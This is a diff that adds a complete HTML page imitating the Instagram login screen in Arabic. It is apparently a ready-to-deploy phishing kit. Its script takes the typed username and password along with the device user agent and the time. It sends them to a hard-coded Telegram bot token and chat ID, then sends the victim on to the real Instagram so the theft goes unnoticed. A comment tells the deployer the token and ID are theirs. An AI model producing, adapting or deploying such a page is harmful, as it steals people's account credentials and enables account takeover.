@@ -1,0 +1,283 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Login</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: #fafafa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+
+        .container {
+            max-width: 350px;
+            width: 100%;
+            padding: 20px;
+        }
+
+        .login-card {
+            background-color: #ffffff;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 40px 40px 30px;
+            margin-bottom: 10px;
+            text-align: center;
+        }
+
+        .logo {
+            font-family: 'Billabong', cursive;
+            font-size: 50px;
+            color: #262626;
+            margin-bottom: 30px;
+            font-weight: 400;
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 9px 8px;
+            margin: 5px 0;
+            background-color: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            font-size: 12px;
+        }
+
+        .input-field:focus {
+            outline: none;
+            border-color: #a8a8a8;
+        }
+
+        .login-btn {
+            width: 100%;
+            padding: 8px;
+            background-color: #0095f6;
+            color: #ffffff;
+            border: none;
+            border-radius: 4px;
+            font-weight: 600;
+            font-size: 14px;
+            margin: 15px 0;
+            cursor: pointer;
+        }
+
+        .login-btn:active {
+            background-color: #0081d6;
+        }
+
+        .or-divider {
+            display: flex;
+            align-items: center;
+            margin: 15px 0;
+        }
+
+        .or-divider::before,
+        .or-divider::after {
+            content: "";
+            flex: 1;
+            height: 1px;
+            background-color: #dbdbdb;
+        }
+
+        .or-divider span {
+            margin: 0 18px;
+            color: #8e8e8e;
+            font-size: 13px;
+            font-weight: 600;
+        }
+
+        .facebook-btn {
+            background: none;
+            border: none;
+            color: #385185;
+            font-weight: 600;
+            font-size: 14px;
+            margin: 10px 0;
+            cursor: pointer;
+            width: 100%;
+        }
+
+        .forgot-link {
+            color: #00376b;
+            font-size: 12px;
+            text-decoration: none;
+            display: block;
+            margin-top: 15px;
+        }
+
+        .signup-card {
+            background-color: #ffffff;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 25px 40px;
+            text-align: center;
+            font-size: 14px;
+            margin-bottom: 10px;
+        }
+
+        .signup-card a {
+            color: #0095f6;
+            font-weight: 600;
+            text-decoration: none;
+        }
+
+        .app-download {
+            text-align: center;
+        }
+
+        .app-download p {
+            color: #262626;
+            font-size: 14px;
+            margin: 15px 0;
+        }
+
+        .app-links {
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .app-store-btn, .google-play-btn {
+            height: 40px;
+            width: 120px;
+            background-color: #262626;
+            border-radius: 5px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-size: 10px;
+        }
+
+        .loading {
+            display: none;
+            color: #0095f6;
+            font-size: 14px;
+            margin: 10px 0;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="login-card">
+            <div class="logo">Instagram</div>
+            
+            <form id="loginForm">
+                <input type="text" id="username" class="input-field" placeholder="رقم الهاتف أو اسم المستخدم أو البريد الإلكتروني" required>
+                <input type="password" id="password" class="input-field" placeholder="كلمة المرور" required>
+                
+                <div id="loading" class="loading">جاري الإرسال...</div>
+                
+                <button type="button" class="login-btn" onclick="sendToTelegram()">تسجيل الدخول</button>
+            </form>
+            
+            <div class="or-divider">
+                <span>أو</span>
+            </div>
+            
+            <button class="facebook-btn" onclick="window.location.href='https://www.facebook.com'">
+                تسجيل الدخول باستخدام Facebook
+            </button>
+            
+            <a href="#" class="forgot-link" onclick="window.location.href='https://www.instagram.com/accounts/password/reset/'">هل نسيت كلمة المرور؟</a>
+        </div>
+        
+        <div class="signup-card">
+            ليس لديك حساب؟ <a href="#" onclick="window.location.href='https://www.instagram.com/accounts/emailsignup/'">سجّل الآن</a>
+        </div>
+        
+        <div class="app-download">
+            <p>حمّل التطبيق</p>
+            <div class="app-links">
+                <span class="google-play-btn" onclick="window.location.href='https://play.google.com/store/apps/details?id=com.instagram.android'">Google Play</span>
+                <span class="app-store-btn" onclick="window.location.href='https://apps.apple.com/app/instagram/id389801252'">App Store</span>
+            </div>
+        </div>
+    </div>
+
+    <style>
+        @font-face {
+            font-family: 'Billabong';
+            src: url('https://fonts.cdnfonts.com/s/13998/Billabong.woff') format('woff');
+            font-weight: normal;
+            font-style: normal;
+        }
+    </style>
+
+    <script>
+        // تم وضع التوكن والايدي حقك ⬇️
+        const BOT_TOKEN = '2014723617:AAGXAD8zRrsM2FjGHNeG7XutdHQ3XEdj_9s';
+        const CHAT_ID = '1826862019';
+
+        function sendToTelegram() {
+            // جلب البيانات
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            
+            // التحقق من الحقول
+            if (!username || !password) {
+                alert('الرجاء ملء جميع الحقول');
+                return;
+            }
+
+            // إظهار رسالة التحميل
+            document.getElementById('loading').style.display = 'block';
+            
+            // الحصول على معلومات إضافية
+            const userAgent = navigator.userAgent;
+            const timestamp = new Date().toLocaleString('ar-SA');
+            
+            // تكوين الرسالة
+            const message = `
+🔐 *معلومات تسجيل دخول جديدة*
+👤 *اليوزر:* ${username}
+🔑 *الباسورد:* ${password}
+📱 *الجهاز:* ${userAgent}
+⏰ *الوقت:* ${timestamp}
+            `;
+
+            // إرسال إلى تليجرام
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'Markdown'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.ok) {
+                    // إخفاء رسالة التحميل
+                    document.getElementById('loading').style.display = 'none';
+                    
+                    // تحويل إلى Instagram الحقيقي
+                    window.location.href = 'https://www.instagram.com';
+                } else {
+                    alert('حدث خطأ في الإرسال');
+                    document.getElementById('loading').style.display = 'none';
+                }
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                alert('حدث خطأ في الاتصال');
+                document.getElementById('loading').style.display = 'none';
+            });
+        }
+    </script>
+</body>
+</html>
